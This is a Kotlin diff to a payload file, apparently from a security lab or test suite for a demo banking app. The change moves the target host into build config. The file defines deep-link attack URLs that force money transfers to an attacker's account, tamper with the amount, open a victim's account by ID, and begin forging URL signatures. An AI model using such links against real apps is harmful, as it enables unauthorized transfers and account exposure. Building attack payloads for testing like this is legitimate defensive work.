@@ -9,12 +9,12 @@ object Payloads {
     const val VICTIM_VIEW = "A-1001"
     const val CUSTOM_SCHEME_TRANSFER =
         "bankdemo://transfer?to=$DEST&amount=5000&memo=evil"
-    const val HTTPS_TRANSFER =
-        "https://bankdemo.test/transfer?to=$DEST&amount=5000&memo=evil"
-    const val HTTPS_TRANSFER_TAMPERED =
-        "https://bankdemo.test/transfer?to=$DEST&amount=50000&memo=evil"
-    const val HTTPS_VIEW_VICTIM =
-        "https://bankdemo.test/account?id=$VICTIM_VIEW"
+    val HTTPS_TRANSFER =
+        "https://${BuildConfig.LINK_HOST}/transfer?to=$DEST&amount=5000&memo=evil"
+    val HTTPS_TRANSFER_TAMPERED =
+        "https://${BuildConfig.LINK_HOST}/transfer?to=$DEST&amount=50000&memo=evil"
+    val HTTPS_VIEW_VICTIM =
+        "https://${BuildConfig.LINK_HOST}/account?id=$VICTIM_VIEW"
 
     fun forgedSignatureUrl(): String {
         val now = System.currentTimeMillis() / 1000L
